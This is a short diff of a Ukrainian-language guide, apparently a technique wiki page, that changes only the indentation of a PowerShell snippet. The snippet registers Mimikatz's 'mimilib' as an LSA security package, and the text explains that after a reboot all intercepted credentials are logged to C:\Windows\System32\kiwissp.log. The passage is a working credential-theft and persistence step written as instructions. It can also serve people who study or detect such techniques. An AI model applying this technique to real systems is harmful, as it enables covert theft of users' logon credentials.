@@ -19,7 +19,7 @@ $packages
 Додайте `mimilib`, не замінюючи наявні пакети:
 ```powershell
 if ($packages -notcontains 'mimilib') {
-Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
+    Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
 }
 ```
 Після перезавантаження пакет завантажується в LSA, а всі наступні перехоплені облікові дані записуються цією реалізацією до `C:\Windows\System32\kiwissp.log`.<sup>[[2]](#references)[[3]](#references)</sup>
